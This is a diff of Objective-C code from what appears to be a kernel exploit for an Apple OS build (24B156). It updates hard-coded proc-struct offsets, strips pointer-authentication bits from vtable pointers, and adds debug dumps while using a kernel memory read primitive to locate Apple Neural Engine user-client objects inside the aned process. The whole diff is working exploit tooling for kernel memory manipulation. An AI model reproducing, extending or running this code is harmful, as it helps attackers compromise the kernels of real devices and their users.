@@ -1161,8 +1161,14 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
 
 static const uint64_t kRouteBAllprocLinkVA   = 0xfffffe000b6fc600ULL;
 static const size_t   kRouteBProcListOff     = 0x00;
-static const size_t   kRouteBProcTaskOff     = 0x10;  /* PAC'd, XNU-stable */
-static const size_t   kRouteBProcCommOff     = 0x34;
+/* beta70: the 24B156 proc struct is much fatter than XNU-t6000 -- p_comm
+   is at +0x558 (proven by the 16:13 run: "toolkitd", "IMDPersistence-
+   Agent", "MTLCompilerService", "aned" at proc#130) and p_task lives
+   at +0x18 (PAC-signed). p_pid is the low int32 at +0x20 (launchd=1,
+   aned=219 in that run). */
+static const size_t   kRouteBProcTaskOff     = 0x18;
+static const size_t   kRouteBProcPidOff      = 0x20;
+static const size_t   kRouteBProcCommOff     = 0x558;
 static const uint64_t kRouteBVtableHintsUC   = 0x8024208ULL; /* ANEClientHintsUserClient stored */
 static const uint64_t kRouteBVtableHints     = 0x8023c18ULL; /* ANEClientHints stored */
 static const uint64_t kRouteBVtableResource  = 0x801f328ULL; /* OSValueObject<ANEProgramResource*> stored */
@@ -1183,7 +1189,9 @@ static BOOL RouteBIsKernelVA(uint64_t value) {
 }
 
 static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
-    return (storedVptr & 0x0000ffffffffffffULL) == expected;
+    /* beta70: stored vptrs are PAC-signed (e.g. 0xe1f77e29de000f00), so
+       strip the PAC before comparing against the link VA. */
+    return RouteBStripPAC(storedVptr) == expected;
 }
 
 - (BOOL)routeBReadQword:(uint64_t)address value:(uint64_t *)out {
@@ -1205,13 +1213,34 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
 // Scan one task's field window for an ANE user client. Returns the user
 // client object VA, or 0.
 - (uint64_t)routeBScanTaskForANEClient:(uint64_t)task
-                                   tag:(NSString *)tag {
+                                   tag:(NSString *)tag
+                               verbose:(BOOL)verbose {
+    // beta71: ground-truth dump of the task window. The 16:13 run found
+    // aned (p_comm +0x558, p_task +0x18 PAC'd, p_pid +0x20 low) but the
+    // vtable scan missed -- we need the raw candidate pointers and their
+    // first words to nail the vptr encoding (link VA vs slide-relative
+    // vs MetaClass+0x10 convention).
+    NSUInteger candDumped = 0;
+    if (verbose) {
+        for (NSUInteger off = 0; off <= 0x40; off += 8) {
+            uint64_t word = 0;
+            [self routeBReadQword:task + off value:&word];
+            if (word)
+                [self emit:[NSString stringWithFormat:@"ROUTE-B %@ task raw +0x%03zx=%@",
+                    tag, off, KRWHex64(word)]];
+        }
+    }
     for (NSUInteger off = 0; off <= 0x200; off += 8) {
         uint64_t ptr = [self routeBReadStrip:task + off];
         if (!RouteBIsKernelVA(ptr)) continue;
         uint64_t v0 = 0, v18 = 0;
         [self routeBReadQword:ptr value:&v0];
         [self routeBReadQword:ptr + 0x18 value:&v18];
+        if (verbose && candDumped < 1200) {
+            candDumped += 1;
+            [self emit:[NSString stringWithFormat:@"ROUTE-B %@ task cand +0x%03zx=%@ v0=%@ v18=%@",
+                tag, off, KRWHex64(ptr), KRWHex64(v0), KRWHex64(v18)]];
+        }
         if (RouteBVtableHit(v0, kRouteBVtableHintsUC) ||
             RouteBVtableHit(v0, kRouteBVtableHints) ||
             RouteBVtableHit(v18, kRouteBVtableHintsUC) ||
@@ -1478,7 +1507,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
         }
         uint64_t task = [self routeBReadStrip:anedProc + kRouteBProcTaskOff];
         if (RouteBIsKernelVA(task)) {
-            uc = [self routeBScanTaskForANEClient:task tag:tag];
+            uc = [self routeBScanTaskForANEClient:task tag:tag verbose:YES];
         }
         if (!uc) {
             // Sweep every canonical kernel pointer in the proc struct.
@@ -1487,7 +1516,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
                 uint64_t ptr = [self routeBReadStrip:anedProc + off];
                 if (!RouteBIsKernelVA(ptr)) continue;
                 if (ptr == anedProc) continue;
-                uc = [self routeBScanTaskForANEClient:ptr tag:tag];
+                uc = [self routeBScanTaskForANEClient:ptr tag:tag verbose:YES];
                 if (uc) {
                     [self emit:[NSString stringWithFormat:
                         @"ROUTE-B task-found via anedProc+0x%03zx=%@",
@@ -1513,7 +1542,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
                 [self routeBReadStrip:entry + kRouteBProcTaskOff];
             if (RouteBIsKernelVA(task)) {
                 scanned += 1;
-                uc = [self routeBScanTaskForANEClient:task tag:tag];
+                uc = [self routeBScanTaskForANEClient:task tag:tag verbose:NO];
                 if (uc) {
                     [self emit:[NSString stringWithFormat:
                         @"ROUTE-B %@ fallback HIT proc=%@ (scanned %lu)",
